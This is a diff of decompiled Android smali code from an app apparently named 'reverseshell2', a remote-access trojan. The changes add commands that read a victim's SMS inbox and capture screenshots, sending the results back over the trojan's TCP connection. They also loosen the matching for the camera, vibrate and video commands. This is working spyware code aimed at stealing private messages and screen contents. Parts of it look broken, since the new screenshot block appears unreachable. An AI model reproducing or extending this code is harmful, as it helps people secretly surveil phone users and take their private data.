@@ -462,7 +462,7 @@
 
     .line 131
     :cond_2
-    const-string v0, "takepic \\d"
+    const-string v0, "takepic \\d+"
 
     invoke-virtual {v10, v0}, Ljava/lang/String;->matches(Ljava/lang/String;)Z
 
@@ -868,7 +868,7 @@
 
     .line 187
     :cond_b
-    const-string v0, "vibrate \\d"
+    const-string v0, "vibrate \\d+"
 
     invoke-virtual {v10, v0}, Ljava/lang/String;->matches(Ljava/lang/String;)Z
 
@@ -965,6 +965,12 @@
 
     .line 197
     .local v0, "box":[Ljava/lang/String;
+    array-length v11, v0
+
+    const/4 v12, 0x2
+
+    if-lt v11, v12, :cond_e
+
     const/4 v11, 0x1
 
     aget-object v12, v0, v11
@@ -1020,7 +1026,7 @@
 
     move-result v3
 
-    if-eqz v3, :cond_e
+    if-eqz v3, :cond_gen
 
     .line 202
     sget-object v3, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
@@ -1055,6 +1061,59 @@
     goto :goto_8
 
     .line 206
+    :cond_gen
+    const/4 v3, 0x1
+
+    aget-object v3, v0, v3
+
+    new-instance v11, Ljava/lang/StringBuilder;
+
+    invoke-direct {v11}, Ljava/lang/StringBuilder;-><init>()V
+
+    const-string v12, "readSMS "
+
+    invoke-virtual {v11, v12}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v11
+
+    invoke-virtual {v11, v3}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v11
+
+    const-string v12, "\n"
+
+    invoke-virtual {v11, v12}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v11
+
+    invoke-virtual {v11}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+
+    move-result-object v11
+
+    sget-object v12, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    invoke-virtual {v11, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v11
+
+    invoke-virtual {v12, v11}, Ljava/io/OutputStream;->write([B)V
+
+    iget-object v11, v1, Lcom/example/reverseshell2/tcpConnection;->readSMS:Lcom/example/reverseshell2/Payloads/readSMS;
+
+    invoke-virtual {v11, v3}, Lcom/example/reverseshell2/Payloads/readSMS;->readSMSBox(Ljava/lang/String;)Ljava/lang/String;
+
+    move-result-object v11
+
+    sget-object v12, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    invoke-virtual {v11, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v11
+
+    invoke-virtual {v12, v11}, Ljava/io/OutputStream;->write([B)V
+
+    goto :goto_8
+
     :cond_e
     sget-object v3, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
 
@@ -1267,7 +1326,7 @@
 
     .line 233
     :cond_12
-    const-string v0, "startVideo \\d"
+    const-string v0, "startVideo \\d+"
 
     invoke-virtual {v10, v0}, Ljava/lang/String;->matches(Ljava/lang/String;)Z
 
@@ -1455,6 +1514,88 @@
 
     goto/16 :goto_3
 
+    const-string v0, "screenshot"
+
+    invoke-virtual {v10, v0}, Ljava/lang/String;->equals(Ljava/lang/Object;)Z
+
+    move-result v0
+
+    if-eqz v0, :cond_shot
+
+    :try_start_shot
+    iget-object v0, v1, Lcom/example/reverseshell2/tcpConnection;->functions:Lcom/example/reverseshell2/functions;
+
+    iget-object v2, v1, Lcom/example/reverseshell2/tcpConnection;->activity:Landroid/app/Activity;
+
+    invoke-virtual {v0, v2}, Lcom/example/reverseshell2/functions;->getScreenUp(Landroid/app/Activity;)V
+
+    sget-object v0, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    const-string v2, "screenshot\n"
+
+    invoke-virtual {v2, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v2
+
+    invoke-virtual {v0, v2}, Ljava/io/OutputStream;->write([B)V
+
+    new-instance v0, Landroid/content/Intent;
+
+    iget-object v2, v1, Lcom/example/reverseshell2/tcpConnection;->context:Landroid/content/Context;
+
+    const-class v3, Lcom/example/reverseshell2/screenCapture;
+
+    invoke-direct {v0, v2, v3}, Landroid/content/Intent;-><init>(Landroid/content/Context;Ljava/lang/Class;)V
+
+    const/high16 v3, 0x10000000
+
+    invoke-virtual {v0, v3}, Landroid/content/Intent;->addFlags(I)Landroid/content/Intent;
+
+    move-result-object v0
+
+    invoke-virtual {v2, v0}, Landroid/content/Context;->startActivity(Landroid/content/Intent;)V
+
+    new-instance v0, Lcom/example/reverseshell2/tcpConnection$7;
+
+    invoke-direct {v0}, Lcom/example/reverseshell2/tcpConnection$7;-><init>()V
+
+    new-instance v2, Ljava/lang/Thread;
+
+    invoke-direct {v2, v0}, Ljava/lang/Thread;-><init>(Ljava/lang/Runnable;)V
+
+    invoke-virtual {v2}, Ljava/lang/Thread;->start()V
+    :try_end_shot
+    .catch Ljava/lang/Exception; {:try_start_shot .. :try_end_shot} :catch_shot
+
+    :cond_shot_tail
+    move-object/from16 v4, v16
+
+    move-object/from16 v3, v17
+
+    move-object/from16 v2, v18
+
+    const/16 v11, 0x15
+
+    const/4 v12, 0x1
+
+    goto/16 :goto_3
+
+    :catch_shot
+    move-exception v0
+
+    sget-object v2, Lcom/example/reverseshell2/tcpConnection;->out:Ljava/io/OutputStream;
+
+    const-string v3, "END123\n"
+
+    invoke-virtual {v3, v8}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v3
+
+    invoke-virtual {v2, v3}, Ljava/io/OutputStream;->write([B)V
+
+    goto :cond_shot_tail
+
+    :cond_shot
     .line 261
     :cond_16
     const-string v0, "getMACAddress"
